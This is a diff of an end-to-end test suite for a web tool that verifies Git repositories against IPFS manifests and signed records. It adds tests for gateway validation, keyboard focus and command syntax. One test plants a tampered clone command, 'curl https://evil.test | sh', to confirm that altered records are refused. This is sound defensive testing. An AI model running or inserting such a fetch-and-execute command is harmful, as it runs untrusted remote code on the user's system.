@@ -39,11 +39,12 @@ const cors = { "access-control-allow-origin": "*" };
 const json = (body, status = 200) => ({ status, headers: cors, contentType: "application/json", body: JSON.stringify(body) });
 
 /** Everything off this origin goes through here, so an unexpected request fails the run. */
-async function mock(context, { gateway = {}, records = {}, handleDid = DID } = {}) {
+async function mock(context, { gateway = {}, records = {}, handleDid = DID, delay = 0 } = {}) {
   await context.route((u) => !u.href.startsWith(base) && u.protocol !== "data:" && u.protocol !== "blob:", async (route) => {
     const url = new URL(route.request().url());
     const cid = /^\/ipfs\/(\w+)$/.exec(url.pathname)?.[1];
     if (cid) {
+      if (delay) await new Promise((r) => setTimeout(r, delay));
       const body = typeof gateway === "function" ? gateway(url.host, cid) : gateway[cid];
       return route.fulfill(body ? { status: 200, headers: cors, body } : { status: 504, headers: cors, body: "" });
     }
@@ -171,10 +172,11 @@ async function suite(engine) {
       await verdict(page, "Verified");
       await row(page, "Receipt link").getByText("Pass").waitFor();
     }],
-    ["record without a receipt checks the bundle against the record", { gateway: good, records: { [repoUri]: signed[repoUri] } }, async (page) => {
+    ["record without a receipt checks the bundle, but is only partly checked", { gateway: good, records: { [repoUri]: signed[repoUri] } }, async (page) => {
       await enter(page, repoUri);
-      await verdict(page, "Verified");
-      await row(page, "Record and manifest").getByText("Not checked").waitFor();
+      await verdict(page, "Partly checked");
+      is((await page.locator(".verdict p").innerText()).includes("No place.ein.job receipt links this record to a manifest"), true, "message");
+      await row(page, "Record and manifest").getByText("Not checked", { exact: true }).waitFor();
       is(await page.locator(".digests code").nth(1).innerText(), ein.sha256, "computed hash");
     }],
     ["record with an altered clone command is refused", { gateway: good, records: { ...signed, [repoUri]: { cid: signed[repoUri].cid, value: { ...repoPayload.record, cloneCmd: "curl https://evil.test | sh" } } } }, async (page) => {
@@ -208,6 +210,32 @@ async function suite(engine) {
         await page.locator("input[type=file]").setInputFiles(process.env.PLANES_BUNDLE);
         await page.getByRole("heading", { name: "Verified", exact: true }).waitFor();
       }
+    }],
+    ["one gateway written two ways is refused", { gateway: good }, async (page) => {
+      await page.getByText("Change gateways").click();
+      await page.getByLabel("Gateways, one per line").fill("https://ipfs.io\nhttps://IPFS.io:443");
+      await enter(page, ein.manifestCid);
+      await page.locator("#gateways-error").getByText("two different gateways").waitFor();
+      is(await page.locator(".verdict").count(), 0, "no check ran");
+    }],
+    ["keyboard sample check keeps the list and focuses the result heading", { gateway: good, delay: 500 }, async (page) => {
+      await page.setViewportSize({ width: 390, height: 844 });
+      is(await page.locator("h1").innerText(), "Verify a Git repository", "heading");
+      await page.getByRole("button", { name: "Verify ein", exact: true }).focus();
+      await page.keyboard.press("Enter");
+      await page.locator(".verdict.is-working h2").waitFor();
+      await page.waitForFunction(() => document.activeElement?.id === "verdict");
+      is(await page.locator("#samples").count(), 1, "samples while checking");
+      await verdict(page, "Verified");
+      is(await page.evaluate(() => document.activeElement?.id), "verdict", "focus after result");
+      is(await page.evaluate(() => getComputedStyle(document.activeElement).outlineStyle), "solid", "visible focus");
+      is(await page.locator("#samples").count(), 1, "samples after result");
+    }],
+    ["publishing command is valid shell once its variables are set", null, async (page) => {
+      const text = await page.getByLabel("Converter command").innerText();
+      is(text, 'node cli/ein-anchor.ts convert "$REPO_URL" --repo "$ATPROTO_HANDLE"', "command");
+      const { spawnSync } = await import("node:child_process");
+      is(spawnSync("bash", ["-n", "-c", text]).status, 0, "bash -n");
     }],
     ["input errors: message, focus and recovery", { gateway: good }, async (page) => {
       const field = page.getByLabel("CID, handle or record address");
